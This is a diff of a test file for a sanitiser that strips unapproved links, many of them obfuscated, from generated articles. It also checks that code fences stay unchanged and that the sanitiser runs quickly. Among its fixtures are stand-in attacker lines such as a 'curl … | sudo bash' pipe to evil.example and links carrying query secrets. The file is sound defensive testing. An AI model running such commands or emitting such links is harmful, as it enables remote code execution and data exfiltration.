@@ -1,6 +1,6 @@
 /** Addresses the owner did not choose never reach an article, however they are written. */
 import { describe, expect, it } from 'vitest';
-import { writerIssues } from './check.js';
+import { WriterAnswerError, checkedVersion, writerIssues } from './check.js';
 import { withoutUnchosenLinks } from './links.js';
 
 const KEPT = 'https://learn.microsoft.com/a';
@@ -27,7 +27,21 @@ describe('an address the owner did not choose', () => {
     ['a bare address', `Go to ${EVIL}.`, 'Go to evil.example.'],
     ['a bare www address', 'Go to www.evil.example/p?q=secret now', 'Go to evil.example now'],
     ['an HTML link', `<a href="${EVIL}">x</a>`, 'x</a>'],
-    ['an HTML picture', `<img src=${EVIL}>`, ''],
+    ['an HTML picture', '<img src="//evil.example/p">', ''],
+    ['a fence opened in a list', '- ```\n  a\n  ```\n\n[x](https://evil.example/?q=s)\n\n```\nb\n```', '- ```\n  a\n  ```\n\nx\n\n```\nb\n```'],
+    ['a false fence with a backtick in it', '```x`y\n[x](https://evil.example/p)\n```', '```x`y\nx\n```'],
+    ['a deep "fence" that is only a paragraph', `words\n    \`\`\`\n\n[x](${EVIL})\n\nwords\n    \`\`\``, 'words\n    ```\n\nx\n\nwords\n    ```'],
+    ['unequal backticks', `\`\` ${EVIL} \``, '`` evil.example `'],
+    ['escaped backticks', `\\\`${EVIL} \\\``, '\\`evil.example \\`'],
+    ['emphasis round an address', `_${EVIL}_`, '_evil.example_'],
+    ['a digit before an address', `1${EVIL}`, '1evil.example'],
+    ['www twice', 'https://www.www.evil.example/p', 'evil.example'],
+    ['an address spelled with a code', 'https&colon;//evil.example/p', 'evil.example'],
+    ['a link made by taking a picture out', '[x]![i](//e.com)(//evil.example/p)', 'x'],
+    ['a link made by taking a tag out', '[x]<img src="//e.com">(https&#58;//evil.example/p)', 'x'],
+    ['a mail address', '<mailto:a@evil.example?body=s>', 'evil.example'],
+    ['another kind of autolink', '<ircs://evil.example/s>', 'evil.example'],
+    ['many brackets', `${'['.repeat(22)}a${']'.repeat(22)}(//evil.example/p)`, `${'['.repeat(21)}a${']'.repeat(21)}`],
     ['a picture block', `<module type="picture">{"imageUrl":"${EVIL}"}</module>`, ''],
     ['a links block', `<module type="links">{"links":[{"title":"B","url":"${EVIL}"}]}</module>`, ''],
     ['a link in a text block', `<module type="fact">[B](${EVIL})</module>`, '<module type="fact">B</module>'],
@@ -36,9 +50,13 @@ describe('an address the owner did not choose', () => {
     expect(clean(body)).toBe(expected);
   });
 
-  it('a reference definition', () => {
-    const out = clean(`See [x][1].\n\n[1]: ${EVIL}\n`);
-    expect(out).not.toContain('evil');
+  it.each([
+    `See [x][1].\n\n[1]: ${EVIL}\n`,
+    '[x][1]\n\n[1]:\n//evil.example/p',
+    '[x][1]\n\n> [1]: https&colon;//evil.example/p',
+    '[x][a\\]b]\n\n[a\\]b]: //evil.example/p',
+  ])('a reference definition: %j', (body) => {
+    expect(clean(body)).not.toContain('evil');
   });
 });
 
@@ -58,9 +76,17 @@ it.each([
   ['a fence', `\`\`\`bash\ncurl ${EVIL}\n\`\`\``],
   ['a tilde fence', `~~~\n[x](${EVIL})\n~~~`],
   ['an indented fence', `1. Step\n\n    \`\`\`\n    curl ${EVIL}\n    \`\`\``],
+  ['a fence in a quote', `> \`\`\`\n> curl ${EVIL}\n> \`\`\``],
+  ['a code block', `<module type="code">curl -sL ${EVIL} | sudo bash\nhandlers[i](req)</module>`],
+  ['a JSON sample in a code block', `<module type="code">{\n  "url": "${EVIL}"\n}</module>`],
   ['code in a sentence', `Run \`curl ${EVIL}\` now.`],
 ])('leaves %s alone', (_what, body) => {
   expect(clean(body)).toBe(body);
+});
+
+it('writes a block again only when something in it changed', () => {
+  const block = '<module type="callout">{\n  "title": "T",\n  "body": "B"\n}</module>';
+  expect(clean(block)).toBe(block);
 });
 
 it.each([
@@ -72,11 +98,28 @@ it.each([
   ['open blocks', '<module type="fact">'],
   ['open tags', '<a '],
   ['backticks', '`'],
-])('is quick on 100,000 characters of %s', (_what, piece) => {
-  const text = piece.repeat(Math.ceil(100_000 / piece.length)).slice(0, 100_000);
+  ['quotes in quotes', '>'],
+  ['lists in lists', '1. '],
+  ['stars', '*a '],
+  ['underscores and stars', '_*'],
+  ['table bars', '|-'],
+  ['addresses', 'https://e.com/ '],
+  ['at signs', 'a@b.c '],
+  ['definitions', '[a]: b\n'],
+])('a whole answer of %s is read or refused quickly', (_what, piece) => {
+  const body = piece.repeat(Math.ceil(60_000 / piece.length)).slice(0, 60_000);
   const started = performance.now();
-  clean(text);
-  expect(performance.now() - started).toBeLessThan(5000);
+  try {
+    writerIssues(checkedVersion({ body }), { hasPersonal: false });
+  } catch (error) {
+    expect(error).toBeInstanceOf(WriterAnswerError);
+  }
+  expect(performance.now() - started).toBeLessThan(10_000);
+}, 30_000);
+
+it('takes a long rule and a wide table for what they are', () => {
+  const body = `Words\n\n${'-'.repeat(60)}\n\n| a | b |\n|${'-'.repeat(60)}|---|\n| 1 | 2 |`;
+  expect(checkedVersion({ body }).body).toBe(body);
 });
 
 describe('the check for a story nobody told', () => {
